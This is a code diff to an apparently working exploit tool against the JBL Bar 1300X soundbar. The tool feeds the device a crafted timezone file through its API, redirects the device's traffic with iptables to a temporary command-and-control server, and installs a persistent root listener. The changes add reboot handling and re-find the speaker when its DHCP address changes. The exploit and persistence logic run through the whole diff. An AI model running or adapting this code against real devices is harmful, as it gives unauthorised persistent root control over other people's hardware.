@@ -436,6 +436,26 @@ class ServerManager:
                 pass
             self.server = None
 
+    def update_target(self, new_ip):
+        """Update the target IP, revising iptables redirect rules if in use."""
+        old_ip = self.target_ip
+        if not new_ip or new_ip == old_ip:
+            return
+        self.target_ip = new_ip
+        if not (self.redirect and self.ipt and self.internal_port):
+            return
+        port = str(self.internal_port)
+        nat = ["-t", "nat", "-D", "PREROUTING", "-s", old_ip + "/32",
+               "-p", "tcp", "--dport", "80", "-j", "REDIRECT", "--to-ports", port]
+        flt = ["-D", "INPUT", "-s", old_ip + "/32", "-p", "tcp", "--dport", port, "-j", "ACCEPT"]
+        for _ in range(5):
+            if self._iptables(nat) != 0:
+                break
+        for _ in range(5):
+            if self._iptables(flt) != 0:
+                break
+        self._add_rules()
+
 
 class DeviceAPI:
     def __init__(self, host, cert_path, verbose=False):
@@ -929,13 +949,98 @@ def wait_api_ready(api, timeout=45.0):
     return None
 
 
-def wait_for_stage_reboot(host, auto_down_wait=30.0, manual_wait=180.0, up_timeout=150.0):
-    """Wait for the target to reboot after setSysSetting.
+def _norm_mac(value):
+    return str(value or "").strip().upper().replace("-", ":")
 
-    On the tested firmware, setup-wamp's timezone WAMP call times out after
-    ~5s and its timeout callback invokes SetupWamp::OnRebootSystem(), which
-    reboots the speaker. If the firmware does not auto-reboot, wait for the
-    user to power-cycle it so setup-wamp starts fresh with the crafted TZif.
+
+def device_matches(dev, identity):
+    """Return True if getDeviceInfo matches the original speaker identity.
+
+    The license UUID is temporarily overwritten during the exploit, so match on
+    stable hardware fields first and only fall back to the original UUID.
+    """
+    if not isinstance(dev, dict) or not isinstance(identity, dict):
+        return False
+    if identity.get("serial"):
+        serial = str(dev.get("serial_number") or "")
+        if serial and serial == identity["serial"]:
+            return True
+    for key in ("wlan0_mac", "mac"):
+        want = _norm_mac(identity.get(key))
+        got = _norm_mac(dev.get(key))
+        if want and got and want == got:
+            return True
+    if identity.get("uuid"):
+        uuid = str(dev.get("uuid") or "")
+        if uuid and uuid == identity["uuid"]:
+            return True
+    return False
+
+
+def probe_jbl_at(ip, cert_path, timeout=2.5):
+    """Return getDeviceInfo.device_info from ip, or None if it is not answering."""
+    try:
+        if not tcp_open(ip, 443, 0.8):
+            return None
+        api = DeviceAPI(ip, cert_path, verbose=False)
+        resp = api.post("getDeviceInfo", "{}", timeout=timeout)
+        dev = resp.get("device_info") if isinstance(resp, dict) else None
+        return dev if isinstance(dev, dict) else None
+    except Exception:
+        return None
+
+
+def rediscover_speaker(old_ip, identity, cert_path, timeout=180.0, verbose=False):
+    """Find the speaker again after a reboot if DHCP changed its IPv4 address.
+
+    Tries the old address first, then mDNS, then a local /24 scan fallback.
+    Candidates are accepted only when their getDeviceInfo matches the original
+    speaker's serial number, Wi-Fi MAC, MAC, or license UUID.
+    """
+    start = time.time()
+    last_mdns = 0.0
+    last_scan = 0.0
+    last_note = 0.0
+    while time.time() - start < timeout:
+        dev = probe_jbl_at(old_ip, cert_path)
+        if dev and device_matches(dev, identity):
+            return old_ip, dev
+        now = time.time()
+        if now - last_mdns >= 4.0:
+            last_mdns = now
+            for cand in mdns_discover(verbose=False, timeout=1.5):
+                ip = str(cand.get("ip") or "")
+                if not ip or ip == old_ip:
+                    continue
+                dev = probe_jbl_at(ip, cert_path)
+                if dev and device_matches(dev, identity):
+                    return ip, dev
+        if now - start >= 20.0 and now - last_scan >= 30.0:
+            last_scan = now
+            for cand in scan_jbl_devices(cert_path, verbose=False):
+                ip = str(cand.get("ip") or "")
+                if not ip or ip == old_ip:
+                    continue
+                dev = probe_jbl_at(ip, cert_path)
+                if dev and device_matches(dev, identity):
+                    return ip, dev
+        if verbose and now - last_note >= 15.0:
+            last_note = now
+            info("Still waiting for the speaker to return (%.0fs elapsed; DHCP IP may have changed)..." % (now - start))
+        time.sleep(1.2)
+    return None, None
+
+
+def wait_for_stage_reboot(host, identity, cert_path, verbose=False,
+                          auto_down_wait=35.0, manual_wait=180.0, up_timeout=180.0):
+    """Wait for the target to reboot after the re-armed AP2 timer, then find it again.
+
+    A successful setAP2Reprovision arms a ~5s reboot timer in setup-wamp. If a
+    subsequent setSysSetting/timezone call prevents that timer from firing,
+    main() sends setAP2Reprovision once more after setSysSetting. If the
+    speaker still does not restart, wait for a manual power-cycle. After the
+    reboot, rediscover_speaker allows for a new DHCP address.
+    Returns the speaker's (possibly new) IPv4 address.
     """
     info("Waiting for target HTTPS port 443 to go down (expected automatic reboot)...")
     start = time.time()
@@ -957,35 +1062,46 @@ def wait_for_stage_reboot(host, auto_down_wait=30.0, manual_wait=180.0, up_timeo
             time.sleep(0.5)
     if not down:
         fatal("Target never went offline. Power-cycle the speaker and re-run the tool.")
-    info("Target is offline; waiting for it to boot back up...")
+    info("Target is offline; waiting for it to boot back up (the DHCP IPv4 address may change)...")
     start = time.time()
-    while time.time() - start < up_timeout:
-        if tcp_open(host, 443, 1.0):
-            time.sleep(0.8)
-            info("Target HTTPS port is back up after %.1fs." % (time.time() - start))
-            return
-        time.sleep(0.8)
-    fatal("Target did not come back online within %.0fs after reboot. Check its power/Wi-Fi/IP address." % up_timeout)
+    new_host, _dev = rediscover_speaker(host, identity, cert_path, timeout=up_timeout, verbose=verbose)
+    if not new_host:
+        fatal("Target did not come back online within %.0fs after reboot. Check its power/Wi-Fi/IP address." % up_timeout)
+    if new_host != host:
+        ok("Speaker returned on a new DHCP address: %s -> %s" % (host, new_host))
+    else:
+        info("Target HTTPS port is back up after %.1fs." % (time.time() - start))
+    return new_host
 
 
-def wait_for_verified_reboot(host, port, token, down_timeout=25.0, up_timeout=150.0):
-    """Wait for an explicit reboot of the persistent listener port and verify uptime reset."""
+def wait_for_listener_after_reboot(old_ip, identity, port, token, cert_path, verbose=False,
+                                   down_timeout=25.0, up_timeout=180.0):
+    """After a listener-triggered reboot, rediscover the speaker and verify the listener.
+
+    Returns (ip, output) on success or (None, error_message).
+    """
     start = time.time()
     down = False
     while time.time() - start < down_timeout:
-        if not tcp_open(host, port, 0.7):
+        if not tcp_open(old_ip, port, 0.7):
             down = True
             break
         time.sleep(0.5)
     if not down:
-        return False, "persistent listener port never went down; reboot may have failed"
+        return None, "persistent listener port never went down; reboot may have failed"
+    info("Target is rebooting; waiting for it to return...")
+    new_ip, _dev = rediscover_speaker(old_ip, identity, cert_path, timeout=up_timeout, verbose=verbose)
+    if not new_ip:
+        return None, "speaker did not return within %.0fs after reboot" % up_timeout
+    if new_ip != old_ip:
+        ok("Speaker returned on a new DHCP address: %s -> %s" % (old_ip, new_ip))
     start = time.time()
     while time.time() - start < up_timeout:
-        if tcp_open(host, port, 1.0):
+        if tcp_open(new_ip, port, 1.0):
             time.sleep(1.5)
-            ok_auth, out = test_listener(host, port, token, wait=8.0)
+            ok_auth, out = test_listener(new_ip, port, token, wait=8.0)
             if not ok_auth:
-                return False, out
+                continue
             # Extract uptime to make sure this is a freshly booted instance.
             for line in out.splitlines():
                 parts = line.strip().split()
@@ -993,12 +1109,12 @@ def wait_for_verified_reboot(host, port, token, down_timeout=25.0, up_timeout=15
                     try:
                         uptime = float(parts[0])
                         if uptime < 300.0:
-                            return True, out
+                            return new_ip, out
                     except ValueError:
                         pass
-            return True, out
+            return new_ip, out
         time.sleep(0.8)
-    return False, "listener did not return within %.0fs" % up_timeout
+    return None, "listener did not return within %.0fs" % up_timeout
 
 
 def main():
@@ -1097,11 +1213,14 @@ def main():
         fw = str(dev.get("firmware", ""))
         orig_uuid = str(dev.get("uuid", ""))
         serial = str(dev.get("serial_number", ""))
+        wlan0_mac = str(dev.get("wlan0_mac", ""))
+        mac = str(dev.get("mac", ""))
         ok("Device: %s | firmware %s | serial %s | uuid %s" % (name, fw, serial, orig_uuid))
         if "BAR 1300" not in name.upper() or fw != TESTED_FIRMWARE:
             warn("This procedure was only tested on JBL Bar 1300X firmware %s; continuing cautiously." % TESTED_FIRMWARE)
             if args.strict:
                 fatal("--strict specified and model/firmware did not match exactly")
+        identity = {"serial": serial, "wlan0_mac": wlan0_mac, "mac": mac, "uuid": orig_uuid}
 
         abbr, tzfile, ap2_data = build_tzif_data(host_ip)
         info("TZ abbreviation (%d bytes): %r" % (len(abbr), abbr.decode("latin1")))
@@ -1151,8 +1270,26 @@ def main():
         resp2 = api.post("setSysSetting", sys_data, timeout=10.0)
         info("setSysSetting response: %r" % (resp2,))
 
+        info("Stage 3/4: re-arming the AP2 reboot timer after setSysSetting...")
+        time.sleep(1.0)
+        try:
+            rearm_resp = api.post("setAP2Reprovision", data_json, timeout=10.0)
+            info("setAP2Reprovision re-arm response: %r" % (rearm_resp,))
+            if isinstance(rearm_resp, dict) and "raw" in rearm_resp and (
+                    "unknown command" in str(rearm_resp).lower() or "error" in str(rearm_resp).lower()):
+                warn("Target rejected the AP2 re-arm; relying on the earlier timer or a manual power-cycle.")
+        except Exception as e:
+            warn("AP2 re-arm request failed (%r); relying on the earlier timer or a manual power-cycle." % (e,))
+
         info("Stage 3/4: waiting for target reboot so setup-wamp re-reads the crafted TZif...")
-        wait_for_stage_reboot(target_ip)
+        new_target_ip = wait_for_stage_reboot(target_ip, identity, cert_path, verbose=args.verbose)
+        if new_target_ip != target_ip:
+            target_ip = new_target_ip
+            try:
+                srv_mgr.update_target(target_ip)
+            except Exception as e:
+                warn("Could not update HTTP server target IP: %r" % (e,))
+            api = DeviceAPI(target_ip, cert_path, verbose=args.verbose)
 
         info("Waiting for mTLS API to come back after reboot...")
         post_info = wait_api_ready(api, timeout=45.0)
@@ -1251,9 +1388,11 @@ def main():
                 # Stop temporary C2 server/redirect now; reboot kills the temporary loop.
                 srv_mgr.stop()
                 srv_mgr = None
-                rb_ok, rb_out = wait_for_verified_reboot(target_ip, args.persist_port, token, up_timeout=150.0)
-                if not rb_ok:
+                rb_ip, rb_out = wait_for_listener_after_reboot(
+                    target_ip, identity, args.persist_port, token, cert_path, verbose=args.verbose)
+                if rb_ip is None:
                     fatal("Target did not return with listener after reboot: %r" % rb_out)
+                target_ip = rb_ip
                 ok("Target rebooted and persistent root listener returned!")
                 info("Post-reboot listener output:\n" + rb_out.strip())
                 persist_info = (token, args.persist_port)
